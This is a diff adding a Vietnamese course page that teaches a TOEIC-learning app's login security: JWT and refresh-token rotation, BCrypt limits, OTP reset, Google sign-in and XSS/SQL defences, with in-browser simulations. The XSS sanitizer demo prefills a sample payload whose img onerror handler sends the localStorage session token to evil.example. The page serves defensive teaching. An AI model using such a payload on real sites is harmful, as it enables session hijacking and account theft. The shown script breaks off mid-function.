@@ -1,0 +1,549 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>04. Đăng nhập và bảo mật</title>
+  <link rel="stylesheet" href="assets/style.css" />
+  <style>
+    .jwt-part { word-break: break-all; font-family: var(--mono); font-size: 13px; }
+    .jwt-h { color: #c2410c; } .jwt-p { color: #7c3aed; } .jwt-s { color: #0e7490; }
+    .tok-table td { font-family: var(--mono); font-size: 12.5px; }
+    .lane { display: grid; grid-template-columns: 90px 1fr; gap: 6px; align-items: center; margin: 4px 0; }
+    .bytes span { display: inline-block; margin: 1px; padding: 1px 5px; border-radius: 5px; background: var(--surface); border: 1px solid var(--border); font-family: var(--mono); font-size: 12px; }
+    .bytes span[data-n='2'] { background: var(--warn-bg); } .bytes span[data-n='3'], .bytes span[data-n='4'] { background: var(--bad-bg); }
+    iframe.preview { width: 100%; min-height: 90px; border: 1px solid var(--border); border-radius: 10px; background: #fff; }
+  </style>
+</head>
+<body data-lesson="l04">
+  <header id="top"></header>
+  <div class="layout">
+    <nav class="toc" id="toc"></nav>
+    <main class="content">
+      <header id="hero"></header>
+
+      <section class="sec" id="jwt">
+        <h2>1. Hai loại token</h2>
+        <div class="grid-2">
+          <div class="card"><h4>🎫 Access token (JWT)</h4><p class="small">Sống <b>15 phút</b>. Gửi kèm <b>mọi</b> request trong header <code>Authorization: Bearer …</code>. Ký HS256 bằng <code>Jwt:Key</code> (≥ 32 byte). Máy chủ <b>không lưu</b> — chỉ cần kiểm chữ ký là biết thật hay giả.</p></div>
+          <div class="card"><h4>🔄 Refresh token</h4><p class="small">Sống <b>7 ngày</b>. 64 byte ngẫu nhiên (base64), <b>chỉ</b> gửi tới <code>/auth/refresh</code> và <code>/auth/logout</code>. DB chỉ lưu <b>SHA-256</b> của nó (cột <code>RefreshTokens.TokenHash</code> CHAR(64)) — lộ DB cũng không dùng được.</p></div>
+        </div>
+        <script type="text/x-code" data-lang="cs" data-src="ToeicMind/Services/Auth/JwtService.cs:17">
+          var claims = new List<Claim> {
+              new(ClaimTypes.NameIdentifier, user.UserId.ToString()),   // → "nameid" trong JWT
+              new(ClaimTypes.Name, user.Username),                     // → "unique_name"
+              new(ClaimTypes.Email, user.Email),                       // → "email"
+              new(ClaimTypes.Role, user.Role.ToString()),              // → "role": LEARNER | ADMIN
+              new(JwtRegisteredClaimNames.Jti, Guid.NewGuid().ToString()),
+          };
+          var token = new JwtSecurityToken(issuer, audience, claims, notBefore: now, expires: now.AddMinutes(15),
+              signingCredentials: new SigningCredentials(key, SecurityAlgorithms.HmacSha256));
+        </script>
+        <div class="sim">
+          <div class="sim-title">Phòng lab JWT — tự ký, tự giải mã, thử giả mạo</div>
+          <div class="form-row">
+            <label>UserId<input type="number" id="j-id" value="7" style="width:80px" /></label>
+            <label>Tên<input type="text" id="j-name" value="Minh" /></label>
+            <label>Role<select id="j-role"><option>LEARNER</option><option>ADMIN</option></select></label>
+            <label>Sống (phút)<input type="number" id="j-min" value="15" style="width:80px" /></label>
+          </div>
+          <div class="form-row">
+            <label style="flex:1">Khóa bí mật Jwt:Key (chỉ máy chủ biết)<input type="text" id="j-key" value="day-la-khoa-bi-mat-dai-it-nhat-32-byte!!" style="width:100%" /></label>
+            <button class="btn btn-primary" id="j-sign" type="button">Ký token</button>
+          </div>
+          <div class="sim-out">
+            <div class="small muted">Token = <span class="jwt-h">header</span>.<span class="jwt-p">payload</span>.<span class="jwt-s">chữ ký</span></div>
+            <div class="jwt-part" id="j-token"></div>
+            <div class="grid-2" style="margin-top:10px">
+              <div><b class="small">Header (giải mã base64url)</b><pre id="j-head" style="margin:4px 0"></pre></div>
+              <div><b class="small">Payload — ai cũng đọc được!</b><pre id="j-pay" style="margin:4px 0"></pre></div>
+            </div>
+          </div>
+          <div class="btn-row" style="margin-top:10px">
+            <button class="btn" id="j-tamper" type="button">😈 Sửa payload thành role = ADMIN (giữ chữ ký cũ)</button>
+            <button class="btn" id="j-wrongkey" type="button">🔑 Kiểm bằng khóa khác</button>
+            <button class="btn" id="j-verify" type="button">✅ Máy chủ kiểm token hiện tại</button>
+          </div>
+          <div class="log" id="j-log"></div>
+        </div>
+        <div class="callout warn"><b class="title">Hiểu lầm hay gặp</b>JWT <b>không mã hóa</b>, chỉ <b>ký</b>. Ai cầm token cũng đọc được payload (thử dán vào jwt.io). Vì vậy không bao giờ đặt mật khẩu hay dữ liệu nhạy cảm vào claim.</div>
+      </section>
+
+      <section class="sec" id="dang-nhap">
+        <h2>2. Luồng đăng ký / đăng nhập</h2>
+        <div data-flow="login"></div>
+        <div class="table-wrap"><table>
+          <thead><tr><th>Tình huống</th><th>Mã lỗi</th><th>HTTP</th></tr></thead>
+          <tbody>
+            <tr><td>Sai email, sai mật khẩu, hoặc mật khẩu &gt; 72 byte</td><td><code>INVALID_CREDENTIALS</code></td><td>401</td></tr>
+            <tr><td>Tài khoản bị khóa</td><td><code>ACCOUNT_LOCKED</code></td><td>401</td></tr>
+            <tr><td>Tài khoản tạo bằng Google, chưa đặt mật khẩu</td><td><code>NO_PASSWORD_SET</code></td><td>400</td></tr>
+            <tr><td>Đăng ký: email đã có</td><td><code>EMAIL_EXISTS</code></td><td>409</td></tr>
+          </tbody>
+        </table></div>
+        <div class="callout tip"><b class="title">Vì sao sai email và sai mật khẩu trả cùng một mã?</b>Để kẻ xấu không dò được email nào đã đăng ký (chống <i>user enumeration</i>). Email luôn được <code>Trim().ToLowerInvariant()</code> trước khi tra.</div>
+        <p class="small">Code: <a class="src" data-src="ToeicMind/Services/Auth/AuthService.cs:59">AuthService.LoginAsync</a> · <a class="src" data-src="ToeicMind/Controllers/AuthController.cs:36"></a> · <a class="src" data-src="ToeicMindFE/src/features/auth/services/authApi.js:4"></a></p>
+      </section>
+
+      <section class="sec" id="refresh">
+        <h2>3. Làm mới token: xoay vòng + phát hiện dùng lại</h2>
+        <p>Mỗi lần refresh, token cũ bị <b>thu hồi</b> và cấp token mới (<b>rotation</b>). Nếu ai đó đưa lên một token <b>đã bị thu hồi</b>, chắc chắn token đã bị lộ → thu hồi <b>tất cả</b> token của người dùng đó.</p>
+        <div data-flow="refresh"></div>
+        <div class="sim">
+          <div class="sim-title">Mô phỏng bảng RefreshTokens</div>
+          <div class="btn-row" style="flex-wrap:wrap">
+            <button class="btn btn-primary" data-rt="login" type="button">Đăng nhập</button>
+            <button class="btn" data-rt="refresh" type="button">Người dùng refresh</button>
+            <button class="btn" data-rt="steal" type="button">😈 Kẻ trộm copy token hiện tại</button>
+            <button class="btn" data-rt="thief" type="button">😈 Kẻ trộm dùng token đã copy</button>
+            <button class="btn" data-rt="logout" type="button">Đăng xuất</button>
+            <button class="btn" data-rt="reset" type="button">Làm lại</button>
+          </div>
+          <div class="table-wrap" style="margin-top:10px"><table class="tok-table"><thead><tr><th>Id</th><th>TokenHash (SHA-256)</th><th>RevokedAt</th><th>Trạng thái</th></tr></thead><tbody id="rt-rows"></tbody></table></div>
+          <div class="small">Trình duyệt đang giữ: <code id="rt-client">—</code> · Kẻ trộm đang giữ: <code id="rt-thief">—</code></div>
+          <div class="log" id="rt-log"></div>
+        </div>
+        <h3>Phía FE: nhiều request cùng gặp 401 thì chỉ refresh 1 lần</h3>
+        <p>Trang lộ trình gọi 3 API song song. Token vừa hết hạn → cả 3 nhận 401. Nếu mỗi request tự refresh, request thứ 2 sẽ dùng token mà request 1 vừa xoay → máy chủ tưởng là bị trộm → <b>đăng xuất oan</b>.</p>
+        <div class="sim">
+          <div class="sim-title">So sánh: có / không có “activeRefresh”</div>
+          <div class="form-row">
+            <label><span>Cách làm</span><select id="sf-mode"><option value="on">Dùng chung 1 lượt (dự án làm)</option><option value="off">Mỗi request tự refresh</option></select></label>
+            <button class="btn btn-primary" id="sf-run" type="button">Gửi 3 request</button>
+          </div>
+          <div class="log" id="sf-log"></div>
+        </div>
+        <script type="text/x-code" data-lang="js" data-src="ToeicMindFE/src/lib/apiClient.js:97">
+          let activeRefresh = null
+          export async function requestTokenRefresh() {
+            if (activeRefresh) return activeRefresh          // đã có lượt đang chạy → chờ chung
+            activeRefresh = (async () => {
+              const result = await request('/auth/refresh', { method: 'POST', body: { refreshToken } }, true)
+              writeSession(window.localStorage, next)           // lưu phiên mới
+              for (const fn of refreshedListeners) fn(next)     // báo App.jsx cập nhật state
+              return next
+            })().finally(() => { activeRefresh = null })
+            return activeRefresh
+          }
+        </script>
+        <p class="small">Xoay vòng phía máy chủ là một transaction có điều kiện <code>RevokedAt IS NULL</code>, nên hai request refresh cùng lúc chỉ một bên thắng: <a class="src" data-src="ToeicMind/Repositories/Auth/AuthRepository.cs:55">RotateRefreshTokenAsync</a> · <a class="src" data-src="ToeicMind/Services/Auth/AuthService.cs:82">RefreshAsync</a></p>
+      </section>
+
+      <section class="sec" id="moi-request">
+        <h2>4. Kiểm tra lại tài khoản ở mọi request</h2>
+        <p>JWT chỉ chứng minh “token do máy chủ ký và còn hạn”. Nếu Admin <b>khóa</b> tài khoản hoặc <b>đổi role</b>, token cũ vẫn hợp lệ thêm tối đa 15 phút. Dự án chặn điều này bằng <code>OnTokenValidated</code>:</p>
+        <script type="text/x-code" data-lang="cs" data-src="ToeicMind/Program.cs:131">
+          OnTokenValidated = async context => {
+              // Chỉ đọc hai cột cần kiểm tra (mỗi request có token đều chạy truy vấn này)
+              var user = await db.Users.AsNoTracking()
+                  .Where(u => u.UserId == userId)
+                  .Select(u => new { u.Status, u.Role })
+                  .FirstOrDefaultAsync();
+              if (user is null || user.Status != UserStatus.Active || user.Role.ToString() != roleClaim)
+                  context.Fail("Tài khoản không còn quyền sử dụng token");   // → 401
+          },
+        </script>
+        <div class="sim">
+          <div class="sim-title">Thử: Admin khóa tài khoản lúc 10:00, token phát lúc 9:55</div>
+          <div class="form-row">
+            <label>Thời điểm người học gọi API<input type="range" id="mr-t" min="0" max="20" value="7" /></label>
+            <label><span>OnTokenValidated</span><select id="mr-on"><option value="1">Bật (dự án)</option><option value="0">Tắt</option></select></label>
+          </div>
+          <div class="sim-out" id="mr-out"></div>
+        </div>
+        <div class="callout mem"><b class="title">Đánh đổi</b>Mỗi request thêm 1 truy vấn nhỏ (theo khóa chính, chỉ 2 cột) để đổi lấy: <b>khóa tài khoản / hạ quyền có hiệu lực ngay</b>. Refresh cũng kiểm Status nên người bị khóa không lấy được token mới.</div>
+      </section>
+
+      <section class="sec" id="mat-khau">
+        <h2>5. Mật khẩu: BCrypt 72 byte và OTP quên mật khẩu</h2>
+        <p>BCrypt (thuật toán băm chậm, có muối ngẫu nhiên) <b>chỉ dùng 72 byte đầu</b>. Hai mật khẩu giống nhau ở 72 byte đầu sẽ cho cùng kết quả → dự án <b>chặn</b> mật khẩu &gt; 72 byte UTF-8 (<code>PASSWORD_TOO_LONG</code>). Chữ có dấu tiếng Việt chiếm 2–3 byte!</p>
+        <div class="sim">
+          <div class="sim-title">Đếm byte UTF-8 của mật khẩu</div>
+          <label style="display:flex">Mật khẩu<input type="text" id="pw" value="Mậtkhẩucủatôi2026" style="width:100%" /></label>
+          <div class="bytes" id="pw-bytes" style="margin-top:8px"></div>
+          <div class="sim-out" id="pw-out"></div>
+        </div>
+        <script type="text/x-code" data-lang="cs" data-src="ToeicMind/Services/Auth/AuthService.cs:333">
+          private static string? CheckNewPassword(string password, string confirm) =>
+              password != confirm ? "PASSWORD_MISMATCH"
+              : IsTooLong(password) ? "PASSWORD_TOO_LONG" : null;
+          private static bool IsTooLong(string password) => Encoding.UTF8.GetByteCount(password) > MaxPasswordBytes;
+        </script>
+        <h3>Quên mật khẩu bằng OTP</h3>
+        <div class="sim">
+          <div class="sim-title">Mô phỏng OTP (đồng hồ giả lập)</div>
+          <div class="form-row">
+            <label>Email<select id="otp-mail"><option value="ok">minh@example.com (có tài khoản)</option><option value="none">khong-co@example.com</option></select></label>
+            <button class="btn btn-primary" id="otp-send" type="button">Gửi mã</button>
+            <button class="btn" id="otp-ff" type="button">⏩ Tua +30 giây</button>
+            <span class="chip" id="otp-clock">t = 0 s</span>
+          </div>
+          <div class="form-row">
+            <label>Nhập mã 6 số<input type="text" id="otp-in" maxlength="6" style="width:120px" /></label>
+            <button class="btn" id="otp-try" type="button">Đặt lại mật khẩu</button>
+            <span class="small muted" id="otp-mailbox"></span>
+          </div>
+          <div class="log" id="otp-log"></div>
+        </div>
+        <div class="grid-4">
+          <div class="card"><b>6 số</b><p class="small"><code>RandomNumberGenerator</code> (ngẫu nhiên an toàn)</p></div>
+          <div class="card"><b>5 phút</b><p class="small">hết hạn (<code>Email:OtpExpiryMinutes</code>)</p></div>
+          <div class="card"><b>60 giây</b><p class="small">mới được gửi lại</p></div>
+          <div class="card"><b>5 lần</b><p class="small">nhập sai tối đa</p></div>
+        </div>
+        <p class="small">OTP cũng chỉ lưu SHA-256. Đặt lại mật khẩu xong thì <b>thu hồi mọi refresh token</b> (đăng xuất mọi thiết bị). <a class="src" data-src="ToeicMind/Services/Auth/AuthService.cs:192">ForgotPasswordAsync</a> · <a class="src" data-src="ToeicMind/Services/Auth/AuthService.cs:222">ResetPasswordAsync</a></p>
+      </section>
+
+      <section class="sec" id="google">
+        <h2>6. Đăng nhập Google</h2>
+        <div data-flow="google"></div>
+        <div class="callout tip"><b class="title">3 nhánh khi Google trả về người dùng</b>
+          <ol style="margin:0">
+            <li>Đã có user với <code>GoogleId = sub</code> → đăng nhập luôn.</li>
+            <li>Chưa có, nhưng <b>email đã đăng ký</b> → <b>liên kết</b>: ghi GoogleId vào tài khoản đó (nếu tài khoản đã gắn Google khác thì từ chối).</li>
+            <li>Chưa có gì → tạo user mới, <code>PasswordHash = NULL</code>. FE nhắc “đặt mật khẩu” để sau này đăng nhập bằng email được.</li>
+          </ol>
+        </div>
+        <p class="small">Máy chủ không cần client secret: chỉ kiểm chữ ký ID token bằng khóa công khai của Google và <code>Audience = Google:ClientId</code>. <a class="src" data-src="ToeicMind/Services/Auth/GoogleAuthService.cs"></a> · <a class="src" data-src="ToeicMind/Services/Auth/AuthService.cs:251">GoogleLoginAsync</a> · <a class="src" data-src="ToeicMindFE/src/features/auth/components/GoogleSignInButton.jsx:46"></a></p>
+      </section>
+
+      <section class="sec" id="xss-bi-mat">
+        <h2>7. Ba lớp phòng thủ khác</h2>
+        <div class="tabs">
+          <div class="tab-list"><button>XSS</button><button>SQL injection</button><button>Bí mật</button></div>
+          <div class="tab-panel">
+            <p>Đoạn văn Part 6/7 và bài ngữ pháp là <b>HTML do Admin nhập</b>. Nếu chèn thẳng vào trang, một thẻ <code>&lt;img onerror=…&gt;</code> có thể chạy JS và lấy token trong localStorage. Dự án lọc <b>2 lần</b>:</p>
+            <ul>
+              <li><b>Khi lưu</b> (BE): <code>HtmlSanitizer</code> trong <a class="src" data-src="ToeicMind/Services/Grammar/GrammarArticleService.cs:27">GrammarArticleService</a>, <a class="src" data-src="ToeicMind/Services/Exams/ExamContentService.cs:15">ExamContentService</a>.</li>
+              <li><b>Khi hiển thị</b> (FE): <code>DOMPurify</code> trong <a class="src" data-src="ToeicMindFE/src/lib/sanitize.js:5"></a> — cấm <code>style, form, iframe, object, embed</code> và thuộc tính <code>style</code>.</li>
+            </ul>
+            <div class="sim">
+              <div class="sim-title">Thử lọc HTML (mô phỏng DOMPurify)</div>
+              <textarea id="xss-in">&lt;p&gt;Đoạn văn &lt;b&gt;Part 7&lt;/b&gt;&lt;/p&gt;
+&lt;img src="x" onerror="fetch('//evil.example/?t='+localStorage.toeicmind_fe_session)"&gt;
+&lt;script&gt;alert('XSS')&lt;/script&gt;
+&lt;a href="javascript:alert(1)"&gt;bấm vào đây&lt;/a&gt; &lt;span style="color:red"&gt;chữ đỏ&lt;/span&gt;</textarea>
+              <div class="grid-2" style="margin-top:8px">
+                <div><b class="small">HTML sau khi lọc</b><pre id="xss-out" style="white-space:pre-wrap;margin:4px 0"></pre></div>
+                <div><b class="small">Hiển thị (khung cách ly, không chạy JS)</b><iframe class="preview" id="xss-view" sandbox="" title="Xem trước"></iframe></div>
+              </div>
+              <div class="small" id="xss-removed"></div>
+            </div>
+          </div>
+          <div class="tab-panel" hidden>
+            <p>Mọi truy vấn viết bằng <b>LINQ</b> → EF Core sinh SQL có <b>tham số</b>. Ngay cả chỗ gọi thủ tục bằng chuỗi nội suy cũng được tham số hóa:</p>
+            <script type="text/x-code" data-lang="cs" data-cap="EF Core: chuỗi nội suy $&quot;…&quot; trong SqlQuery là FormattableString">
+              _db.Database.SqlQuery<ExamIssueDto>($"EXEC dbo.sp_ValidateExam @ExamId={examId}")
+              // SQL thật gửi đi:  EXEC dbo.sp_ValidateExam @ExamId=@p0     với @p0 = 12
+            </script>
+            <p class="small">Không có chỗ nào ghép chuỗi SQL bằng <code>+</code> hay dùng <code>FromSqlRaw</code> với dữ liệu người dùng.</p>
+          </div>
+          <div class="tab-panel" hidden>
+            <ul>
+              <li>Chuỗi kết nối, <code>Jwt:Key</code>, SMTP, R2, VNPay <code>HashSecret</code> nằm trong <code>.env</code> (git bỏ qua); <code>appsettings.json</code> để trống.</li>
+              <li>API <b>tự dừng khi khởi động</b> nếu khóa JWT &lt; 32 byte hoặc thiếu Issuer/Audience (<a class="src" data-src="ToeicMind/Program.cs:263"></a>).</li>
+              <li>Refresh token, OTP chỉ lưu SHA-256; mật khẩu lưu BCrypt.</li>
+              <li>Bucket R2 riêng tư; người học chỉ nhận link ký hết hạn sau 10 phút.</li>
+              <li>Lỗi 500 chỉ trả <code>traceId</code>, không trả stack trace.</li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="sec" id="kiem-tra">
+        <h2>Kiểm tra nhanh</h2>
+        <div data-quiz></div>
+      </section>
+      <nav id="footer-nav"></nav>
+    </main>
+    <aside class="aside" id="aside"></aside>
+  </div>
+
+  <script src="assets/course.js"></script>
+  <script src="assets/app.js"></script>
+  <script>
+    TM.flows.login = {
+      title: 'Đăng nhập bằng email + mật khẩu',
+      actors: [
+        { id: 'ui', k: 'fe', name: 'AuthPage', sub: 'App.jsx' },
+        { id: 'lib', k: 'fe', name: 'authApi.js', sub: 'apiClient' },
+        { id: 'api', k: 'api', name: 'AuthController', sub: '[AllowAnonymous]' },
+        { id: 'svc', k: 'api', name: 'AuthService', sub: '+ JwtService' },
+        { id: 'db', k: 'db', name: 'SQL Server', sub: 'Users, RefreshTokens' },
+      ],
+      steps: [
+        { f: 'ui', t: 'lib', l: 'login({ email, password })', n: 'Form gửi email + mật khẩu.', s: ['ToeicMindFE/src/features/auth/services/authApi.js:4'] },
+        { f: 'lib', t: 'api', l: 'POST /api/auth/login', n: 'Chưa có token nên không gắn Authorization.' },
+        { f: 'api', t: 'svc', l: 'LoginAsync(dto)', s: ['ToeicMind/Controllers/AuthController.cs:36'] },
+        { f: 'svc', t: 'svc', l: 'Mật khẩu > 72 byte?', n: 'Quá dài → trả luôn INVALID_CREDENTIALS (không băm).' },
+        { f: 'svc', t: 'db', l: 'GetByEmailAsync(email.ToLower())', n: 'Không có → INVALID_CREDENTIALS.' },
+        { f: 'svc', t: 'svc', l: 'Status, PasswordHash, BCrypt.Verify', n: 'Bị khóa → ACCOUNT_LOCKED; tài khoản Google chưa có mật khẩu → NO_PASSWORD_SET; sai → INVALID_CREDENTIALS.', s: ['ToeicMind/Services/Auth/AuthService.cs:59'] },
+        { f: 'svc', t: 'svc', l: 'Tạo JWT 15′ + refresh 64 byte', n: 'CreateAuthResponse: JwtService.GenerateToken và GenerateRefreshToken.', s: ['ToeicMind/Services/Auth/JwtService.cs:17', 'ToeicMind/Services/Auth/JwtService.cs:43'] },
+        { f: 'svc', t: 'db', l: 'INSERT RefreshTokens (TokenHash)', n: 'Chỉ lưu SHA-256 hex, không lưu token gốc.' },
+        { f: 'api', t: 'lib', l: '200 { accessToken, refreshToken, expiresAt, user }', r: true },
+        { f: 'lib', t: 'ui', l: 'Lưu phiên vào localStorage', r: true, n: 'App.jsx lưu vào key <code>toeicmind_fe_session</code> và chuyển sang khu học. Admin dùng key <code>toeicmind_admin_session</code> và chỉ nhận role ADMIN.', s: ['ToeicMindFE/src/features/auth/services/sessionStore.js:4'] },
+      ],
+    }
+    TM.flows.refresh = {
+      title: 'Token hết hạn → tự làm mới → gửi lại request',
+      actors: [
+        { id: 'ui', k: 'fe', name: 'Component', sub: 'vd. trang lộ trình' },
+        { id: 'cl', k: 'fe', name: 'apiClient.js', sub: 'request()' },
+        { id: 'api', k: 'api', name: 'API', sub: 'JWT + AuthController' },
+        { id: 'svc', k: 'api', name: 'AuthService', sub: '+ AuthRepository' },
+        { id: 'db', k: 'db', name: 'RefreshTokens', sub: 'SQL Server' },
+      ],
+      steps: [
+        { f: 'ui', t: 'cl', l: 'GET /api/me/learning-plan (Bearer cũ)' },
+        { f: 'cl', t: 'api', l: 'fetch với token đã quá 15 phút' },
+        { f: 'api', t: 'cl', l: '401 UNAUTHORIZED', r: true, n: 'ValidateLifetime thất bại (ClockSkew = 0).' },
+        { f: 'cl', t: 'cl', l: 'requestTokenRefresh()', n: 'Nếu đã có <code>activeRefresh</code> đang chạy thì chờ chung, không gọi thêm. 401 mang mã nghiệp vụ (vd. INVALID_OLD_PASSWORD) thì không refresh.', s: ['ToeicMindFE/src/lib/apiClient.js:97'] },
+        { f: 'cl', t: 'api', l: 'POST /api/auth/refresh { refreshToken }' },
+        { f: 'api', t: 'svc', l: 'RefreshAsync(token)', s: ['ToeicMind/Services/Auth/AuthService.cs:82'] },
+        { f: 'svc', t: 'db', l: 'Tìm theo SHA-256(token)' },
+        { f: 'svc', t: 'svc', l: 'Đã thu hồi? Hết hạn? User ACTIVE?', n: 'Token đã bị thu hồi mà vẫn được dùng → coi là bị lộ → thu hồi tất cả token của user → 401 INVALID_REFRESH_TOKEN.' },
+        { f: 'svc', t: 'db', l: 'Thu hồi cũ + INSERT mới (1 transaction)', n: 'UPDATE … SET RevokedAt WHERE Id = x AND RevokedAt IS NULL. Không cập nhật được dòng nào = request khác đã xoay trước → thu hồi tất cả.', s: ['ToeicMind/Repositories/Auth/AuthRepository.cs:55'] },
+        { f: 'api', t: 'cl', l: '200 phiên mới', r: true },
+        { f: 'cl', t: 'cl', l: 'writeSession + báo App.jsx', n: 'onSessionRefreshed → App.jsx setSession(next).' },
+        { f: 'cl', t: 'api', l: 'Gửi lại GET /api/me/learning-plan (Bearer mới)', n: 'Gửi lại đúng 1 lần (retry = true). Lần này vẫn 401 thì đăng xuất.' },
+        { f: 'cl', t: 'ui', l: '200 dữ liệu', r: true, n: 'Component không hề biết đã có refresh ở giữa.' },
+      ],
+    }
+    TM.flows.google = {
+      title: 'Đăng nhập với Google',
+      actors: [
+        { id: 'g', k: 'ext', name: 'Google', sub: 'Identity Services' },
+        { id: 'ui', k: 'fe', name: 'GoogleSignInButton', sub: 'AuthPage' },
+        { id: 'api', k: 'api', name: 'AuthController', sub: 'google-login' },
+        { id: 'svc', k: 'api', name: 'AuthService', sub: 'GoogleAuthService' },
+        { id: 'db', k: 'db', name: 'Users', sub: 'GoogleId' },
+      ],
+      steps: [
+        { f: 'ui', t: 'g', l: 'gsi.initialize({ client_id }) + renderButton', n: 'Nạp script Google, Client ID lấy từ VITE_GOOGLE_CLIENT_ID.', s: ['ToeicMindFE/src/features/auth/components/GoogleSignInButton.jsx:46'] },
+        { f: 'g', t: 'ui', l: 'callback({ credential: ID token })', r: true, n: 'Người dùng chọn tài khoản trong cửa sổ của Google. ID token là một JWT do Google ký (RS256).' },
+        { f: 'ui', t: 'api', l: 'POST /api/auth/google-login { idToken }' },
+        { f: 'api', t: 'svc', l: 'GoogleLoginAsync(idToken)', s: ['ToeicMind/Services/Auth/AuthService.cs:251'] },
+        { f: 'svc', t: 'g', l: 'GoogleJsonWebSignature.ValidateAsync', n: 'Kiểm chữ ký bằng khóa công khai của Google, Audience phải là ClientId của dự án, còn hạn.' },
+        { f: 'svc', t: 'svc', l: 'EmailVerified? sub? độ dài?', n: 'Sai → INVALID_GOOGLE_TOKEN.' },
+        { f: 'svc', t: 'db', l: 'Tìm theo GoogleId → theo email → tạo mới', n: 'Có email sẵn thì liên kết (LinkGoogleIdAsync); chưa có thì tạo user LEARNER với PasswordHash = NULL.' },
+        { f: 'svc', t: 'db', l: 'INSERT RefreshTokens' },
+        { f: 'api', t: 'ui', l: '200 phiên (user.hasPassword = false?)', r: true, n: 'Chưa có mật khẩu → FE hiện lời nhắc đặt mật khẩu (POST /api/auth/set-password).' },
+      ],
+    }
+
+    TM.ready.push(() => {
+      const { hmac, b64url, utf8, sha, hex } = TM.crypto
+      const esc = TM.esc
+      const b64urlDecode = (s) => {
+        s = s.replace(/-/g, '+').replace(/_/g, '/')
+        while (s.length % 4) s += '='
+        return new TextDecoder().decode(Uint8Array.from(atob(s), (c) => c.charCodeAt(0)))
+      }
+      // ---------- JWT lab ----------
+      let token = '', key = ''
+      const log = (html) => (document.getElementById('j-log').innerHTML = html)
+      async function sign(header, payload, k) {
+        const h = b64url(utf8(JSON.stringify(header))), p = b64url(utf8(JSON.stringify(payload)))
+        const s = b64url(await hmac('SHA-256', k, `${h}.${p}`))
+        return `${h}.${p}.${s}`
+      }
+      function show(t) {
+        const [h, p, s] = t.split('.')
+        document.getElementById('j-token').innerHTML = `<span class="jwt-h">${h}</span>.<span class="jwt-p">${p}</span>.<span class="jwt-s">${s}</span>`
+        document.getElementById('j-head').textContent = JSON.stringify(JSON.parse(b64urlDecode(h)), null, 2)
+        const pay = JSON.parse(b64urlDecode(p))
+        document.getElementById('j-pay').textContent = JSON.stringify(pay, null, 2) + `\n// exp = ${new Date(pay.exp * 1000).toLocaleTimeString('vi-VN')}`
+      }
+      async function verify(t, k, label) {
+        const [h, p, s] = t.split('.')
+        const expect = b64url(await hmac('SHA-256', k, `${h}.${p}`))
+        const pay = JSON.parse(b64urlDecode(p))
+        const lines = [`<span class="dim">${label}</span>`]
+        const sigOk = expect === s
+        lines.push(sigOk ? '<span class="ok">✓ Chữ ký khớp (HMAC-SHA256 của header.payload bằng Jwt:Key)</span>' : `<span class="bad">✗ Chữ ký KHÔNG khớp: máy chủ tính ra ${expect.slice(0, 16)}… nhưng token mang ${s.slice(0, 16)}…</span>`)
+        if (sigOk) {
+          const now = Date.now() / 1000
+          lines.push(pay.exp > now ? `<span class="ok">✓ Còn hạn (${Math.round(pay.exp - now)} giây nữa)</span>` : '<span class="bad">✗ Hết hạn (ClockSkew = 0)</span>')
+          lines.push(pay.iss === 'ToeicMindApi' && pay.aud === 'ToeicMindClient' ? '<span class="ok">✓ iss/aud đúng</span>' : '<span class="bad">✗ iss/aud sai</span>')
+          lines.push('<span class="ok">→ OnTokenValidated đọc Users.Status, Role…</span>')
+        } else lines.push('<span class="bad">← 401 UNAUTHORIZED. Không biết Jwt:Key thì không thể tạo chữ ký hợp lệ.</span>')
+        log(lines.join('<br>'))
+      }
+      document.getElementById('j-sign').onclick = async () => {
+        const now = Math.floor(Date.now() / 1000), min = Number(document.getElementById('j-min').value) || 15
+        key = document.getElementById('j-key').value
+        const payload = {
+          nameid: String(document.getElementById('j-id').value), unique_name: document.getElementById('j-name').value,
+          email: 'minh@example.com', role: document.getElementById('j-role').value, jti: crypto.randomUUID ? crypto.randomUUID() : String(Math.random()).slice(2),
+          nbf: now, exp: now + min * 60, iat: now, iss: 'ToeicMindApi', aud: 'ToeicMindClient',
+        }
+        token = await sign({ alg: 'HS256', typ: 'JWT' }, payload, key)
+        show(token)
+        const bytes = utf8(key).length
+        log(`<span class="ok">Đã ký token ${token.length} ký tự.</span>${bytes < 32 ? `<br><span class="warn">⚠ Khóa chỉ ${bytes} byte — API thật sẽ từ chối khởi động (cần ≥ 32 byte).</span>` : ''}`)
+      }
+      document.getElementById('j-tamper').onclick = async () => {
+        if (!token) return
+        const [h, p, s] = token.split('.')
+        const pay = JSON.parse(b64urlDecode(p))
+        pay.role = 'ADMIN'
+        token = `${h}.${b64url(utf8(JSON.stringify(pay)))}.${s}`
+        show(token)
+        await verify(token, key, '😈 Đã sửa role → ADMIN, giữ nguyên chữ ký cũ. Máy chủ kiểm:')
+      }
+      document.getElementById('j-wrongkey').onclick = () => token && verify(token, 'khoa-cua-ke-gian-cung-dai-hon-32-byte!!', 'Kiểm bằng một khóa khác:')
+      document.getElementById('j-verify').onclick = () => token && verify(token, document.getElementById('j-key').value, 'Máy chủ kiểm bằng Jwt:Key:')
+      document.getElementById('j-sign').click()
+
+      // ---------- Refresh rotation ----------
+      let rows = [], client = null, thief = null, seq = 0, rlog = []
+      const rnd = () => Array.from(crypto.getRandomValues ? crypto.getRandomValues(new Uint8Array(6)) : [1, 2, 3, 4, 5, 6], (b) => b.toString(36)).join('').slice(0, 8)
+      async function issue() {
+        const raw = 'rt_' + rnd()
+        rows.push({ id: ++seq, raw, hash: hex(await sha('SHA-256', raw)).slice(0, 20) + '…', revoked: null })
+        return raw
+      }
+      const tnow = () => new Date().toLocaleTimeString('vi-VN')
+      async function serverRefresh(raw, who) {
+        const h = hex(await sha('SHA-256', raw)).slice(0, 20) + '…'
+        const row = rows.find((r) => r.hash === h)
+        if (!row) return rlog.push(`<span class="bad">${who}: không tìm thấy token → 401</span>`), null
+        if (row.revoked) {
+          rows.forEach((r) => (r.revoked ||= tnow() + ' (thu hồi hết)'))
+          rlog.push(`<span class="bad">${who} dùng token #${row.id} ĐÃ THU HỒI → nghi bị lộ → thu hồi TẤT CẢ token → 401</span>`)
+          return null
+        }
+        row.revoked = tnow()
+        const next = await issue()
+        rlog.push(`<span class="ok">${who}: token #${row.id} bị thu hồi, cấp token #${seq}</span>`)
+        return next
+      }
+      function drawRt() {
